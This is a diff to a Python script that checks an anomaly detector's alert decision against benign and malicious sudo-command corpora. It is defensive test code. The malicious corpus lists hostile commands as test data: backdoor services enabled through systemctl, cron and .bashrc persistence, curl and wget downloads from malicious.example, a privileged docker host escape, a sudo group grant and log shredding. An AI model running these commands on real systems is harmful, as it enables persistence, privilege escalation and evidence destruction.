@@ -6,11 +6,12 @@ model driven mostly by command length can pass calibration while scoring
 ``curl … | bash`` well *below* the alarm threshold, outranked by a long but
 harmless maintenance one-liner.
 
-This script closes that gap. It scores two corpora against the model and
-threshold currently in the config, and fails when either expectation breaks:
+This script closes that gap. It runs two corpora through the detector's own
+decision (score, risk indicators and a read-only copy of the configured
+behaviour baseline) and fails when either expectation breaks:
 
-* every malicious shape must score above tau (a miss is a blind spot);
-* every benign shape must score below it (a hit is a false positive).
+* every malicious shape must raise an alert (a miss is a blind spot);
+* no benign shape may raise one (a hit is a false positive).
 
 The built-in corpora are deliberately small, generic and readable. **Replace the
 benign half with commands from your own estate**: the point is to prove the
@@ -43,15 +44,16 @@ from __future__ import annotations
 import json
 import os
 import sys
-from typing import Dict, List, Sequence, Tuple
-
-import torch
+import time
+from typing import Any, Dict, List, Optional, Sequence, Tuple
 
 sys.path.insert(0, os.path.dirname(os.path.dirname(os.path.abspath(__file__))))
 
+from src.baseline import BehaviourBaseline  # noqa: E402
 from src.config import load_config  # noqa: E402
-from src.features import LogVectorizer, standardize  # noqa: E402
-from src.model import LogAutoencoder  # noqa: E402
+from src.features import LogVectorizer  # noqa: E402
+from src.pipeline import load_inference_model, process_line  # noqa: E402
+from src.sanitizer import ISOSanitizer  # noqa: E402
 
 # Optional per-deployment corpus. Keep real commands here, out of version
 # control, rather than in the defaults below.
@@ -99,6 +101,14 @@ DEFAULT_MALICIOUS_COMMANDS: Tuple[str, ...] = (
     "/usr/sbin/usermod -aG sudo intruder",
     "/usr/bin/docker run --rm --privileged -v /:/host alpine chroot /host sh",
     "/usr/bin/shred -u /var/log/auth.log",
+    "/usr/bin/systemctl enable evil.service",
+    "/usr/bin/systemctl enable --now /tmp/.x/backdoor.service",
+    "/usr/bin/crontab /tmp/.x/cron",
+    "/usr/bin/tee /etc/cron.d/update",
+    "/usr/bin/tee /etc/systemd/system/sshd-helper.service",
+    "/usr/bin/tee -a /root/.bashrc",
+    "/usr/bin/curl -o /tmp/x http://malicious.example/x",
+    "/usr/bin/wget http://malicious.example/x -O /tmp/x",
 )
 
 
@@ -133,68 +143,94 @@ def load_corpora() -> Tuple[Sequence[str], Sequence[str], Dict[str, str]]:
     return benign, malicious, identity
 
 
-def _score(
-    model: LogAutoencoder,
-    vectorizer: LogVectorizer,
-    command: str,
-    scaler_mean: List[float],
-    scaler_var: List[float],
-    identity: Dict[str, str],
-) -> float:
-    """Return the reconstruction MSE for ``command`` as a sudo-shaped event."""
-    event = {
-        "timestamp": "2026-01-01T11:00:00.000+0000",
-        "agent": {"id": identity["agent_id"], "name": identity["agent_name"]},
-        "data": {
-            "command": command,
-            "srcuser": identity["srcuser"],
-            "dstuser": identity["dstuser"],
-            "pwd": identity["pwd"],
-        },
-    }
-    normalized = standardize(vectorizer.extract_vector(event), scaler_mean, scaler_var)
-    with torch.no_grad():
-        tensor = torch.from_numpy(normalized).unsqueeze(0)
-        error = ((tensor - model(tensor)) ** 2).mean()
-    return float(error)
+class _RecordingInjector:
+    """Stands in for the Wazuh socket and keeps the alerts it is given."""
+
+    def __init__(self) -> None:
+        self.alerts: List[Dict[str, Any]] = []
+
+    def send_alert(self, *_args: Any, **details: Any) -> bool:
+        self.alerts.append(details)
+        return True
+
+
+class DecisionCheck:
+    """Runs commands through the detector's own alert decision, offline."""
+
+    def __init__(self, config_path: str, identity: Dict[str, str]) -> None:
+        config = load_config(config_path)
+        self.tau = float(config["anomaly_threshold_tau"])
+        self.schema_version = config.get("feature_schema_version", "?")
+        self.baseline = BehaviourBaseline.snapshot(config)
+        self._model = load_inference_model(config)
+        self._scaler_mean = config["scaler_mean"]
+        self._scaler_var = config["scaler_var"]
+        self._identity = identity
+        self._sanitizer = ISOSanitizer()
+        self._vectorizer = LogVectorizer()
+
+    def run(self, command: str) -> Tuple[float, Optional[Dict[str, Any]]]:
+        """Return the score of ``command`` and the alert it raises, if any."""
+        identity = self._identity
+        # Today's date, so the baseline is judged as the live detector would.
+        line = json.dumps(
+            {
+                "timestamp": f"{time.strftime('%Y-%m-%d', time.gmtime())}T11:00:00.000+0000",
+                "agent": {"id": identity["agent_id"], "name": identity["agent_name"]},
+                "data": {
+                    "command": command,
+                    "srcuser": identity["srcuser"],
+                    "dstuser": identity["dstuser"],
+                    "pwd": identity["pwd"],
+                },
+            }
+        )
+        injector = _RecordingInjector()
+        score = process_line(
+            line,
+            self._sanitizer,
+            self._vectorizer,
+            self._model,
+            injector,  # type: ignore[arg-type]
+            self.tau,
+            self._scaler_mean,
+            self._scaler_var,
+            recent_alerts={},
+            cooldown=0.0,
+            baseline=self.baseline,
+        )
+        if score is None:
+            raise RuntimeError(f"the detector dropped the command: {command[:72]}")
+        return score, injector.alerts[0] if injector.alerts else None
+
+
+def _raised_by(alert: Optional[Dict[str, Any]]) -> str:
+    if alert is None:
+        return "-"
+    return ",".join(alert["raised_by_indicators"]) or "score"
 
 
 def validate(config_path: str) -> int:
-    """Score both corpora and return the number of failed expectations."""
-    config = load_config(config_path)
-    tau = float(config["anomaly_threshold_tau"])
-
-    model = LogAutoencoder(
-        input_dim=int(config["input_dim"]), latent_dim=int(config["latent_dim"])
-    )
-    model.load_state_dict(torch.load(config["model_save_path"], map_location="cpu"))
-    model.eval()
-    vectorizer = LogVectorizer()
+    """Run both corpora through the alert decision; return the failed expectations."""
     benign, malicious, identity = load_corpora()
+    check = DecisionCheck(config_path, identity)
 
-    print(f"schema v{config.get('feature_schema_version', '?')}  tau={tau:.6f}\n")
+    history = "loaded" if check.baseline is not None else "none (disabled or no file)"
+    print(f"schema v{check.schema_version}  tau={check.tau:.6f}  baseline: {history}\n")
     failures = 0
     for label, corpus, should_alert in (
         ("MALICIOUS", malicious, True),
         ("BENIGN", benign, False),
     ):
-        print(f"--- {label} (expected {'above' if should_alert else 'below'} tau) ---")
+        print(f"--- {label} (expected {'to alert' if should_alert else 'no alert'}) ---")
         for command in corpus:
-            score = _score(
-                model,
-                vectorizer,
-                command,
-                config["scaler_mean"],
-                config["scaler_var"],
-                identity,
-            )
-            alerts = score > tau
-            ok = alerts is should_alert
+            score, alert = check.run(command)
+            ok = (alert is not None) is should_alert
             failures += 0 if ok else 1
-            ratio = score / tau if tau > 0 else float("nan")
+            ratio = score / check.tau if check.tau > 0 else float("nan")
             print(
                 f"  {'ok  ' if ok else 'FAIL'} {score:10.6f}  x{ratio:7.2f} tau  "
-                f"{command[:72]}"
+                f"{command[:72]}  [raised by: {_raised_by(alert)}]"
             )
         print()
 
